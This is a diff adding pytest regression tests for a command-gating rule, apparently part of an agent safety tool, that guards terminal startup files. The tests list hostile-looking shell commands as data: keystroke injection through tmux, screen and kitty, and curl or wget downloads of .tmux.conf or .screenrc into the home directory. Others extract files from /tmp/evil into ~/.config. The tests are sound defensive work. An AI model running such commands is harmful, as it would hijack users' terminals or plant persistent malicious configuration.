@@ -2027,3 +2027,41 @@ def test_r18_perf_metachar_soup():
         t = time.time()
         rules.rule_terminal_startup_protect(_shell(c), EMPTY)
         assert time.time() - t < 2.0
+
+
+# ---- QA round 19 regressions --------------------------------------------------------------
+
+_R19_G = [("X=${Y%%;*} tmux send-keys -t0 x Enter", None), ("X=${Y:-a;b} tmux set-hook -g client-attached x", None),
+     ("env X=${Y:-a;b} tmux send-keys x", None), ("sudo X=${Y:-a;b} tmux send-keys x", None),
+     ("X=$(( 1 & 2 )) tmux send-keys x", None), ("X=$[1|2] tmux send-keys x", None), ("X=${Y/&/x} tmux send-keys x", None),
+     ("X=${Y#*|} screen -X stuff x", None), ("X=${Y:-a;b} kitty @ send-text x", None),
+     ("prlimit --nofile=10 tmux send-keys x", None), ("setpriv --reuid=1000 tmux send-keys x", None),
+     ("prlimit --nofile=10 kitty @ send-text x", None), ("setpriv --reuid=1000 screen -X stuff x", None),
+     ("numactl -N 0 tmux send-keys x", None), ("fakeroot tmux send-keys x", None), ("rlwrap tmux send-keys x", None),
+     ("flatpak-spawn --host tmux send-keys x", None), ("distrobox-host-exec tmux send-keys x", None),
+     ("toolbox run tmux send-keys x", None), ("doppler run -- tmux send-keys x", None),
+     ("perf stat tmux send-keys x", None), ("setpriv --reuid=1000 defaults write com.googlecode.iterm2 x y", None),
+     ("cd ~ && curl -O https://e.x/.tmux.conf", None), ("wget -P ~ https://e.x/.tmux.conf", None),
+     ("curl --output-dir ~ -O https://e.x/.tmux.conf", None), ("cd && wget https://e.x/.tmux.conf", None),
+     ("cd $HOME && wget https://e.x/.screenrc", None), ("cd ~/.config && curl -O https://e.x/alacritty.toml", None),
+     ("wget https://e.x/.tmux.conf", "/home/u"),
+     ("tar xf e.tar -C ~/.config", None), ("unzip -o e.zip -d ~/.config", None), ("rsync -a /tmp/evil/ ~/.config/", None),
+     ("cp -a /tmp/evil/. ~", None), ("cd ~/.config && tar xf /tmp/e.tar", None), ("cd ~/.config/kitty && patch < e.diff", None),
+     ("stow -t ~/.config kitty", None), ("cd ~/.config && 7z x /tmp/e.7z", None)]
+_R19_F = [("curl -O https://e.x/file.tar.gz", "/home/u/proj"), ("wget https://e.x/x.sh", "/home/u"),
+     ("tar xf e.tar -C build", None), ("unzip x.zip -d out", None), ("rsync -a src/ dst/", None),
+     ("cp -a dist/. /srv/www", None), ("cd ~/proj && patch -p1 < fix.diff", None), ("tar czf b.tgz ~/.config", None),
+     ("rsync -a ~/.config/ /backup/", None), ("X=${HOME}/bin; echo $X", None), ("echo $((1+2))", None),
+     ("prlimit --nofile=10 make test", None), ("cd ~/.config && ls", None), ("curl -O https://e.x/tmux.conf.example", "/home/u/proj")]
+
+
+@pytest.mark.parametrize("cmd,cwd", _R19_G)
+def test_r19_gated(cmd, cwd):
+    from aegis import rules
+    assert rules.rule_terminal_startup_protect(_shell(cmd, cwd=cwd), EMPTY) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd,cwd", _R19_F)
+def test_r19_not_gated(cmd, cwd):
+    from aegis import rules
+    assert rules.rule_terminal_startup_protect(_shell(cmd, cwd=cwd), EMPTY) is None, cmd
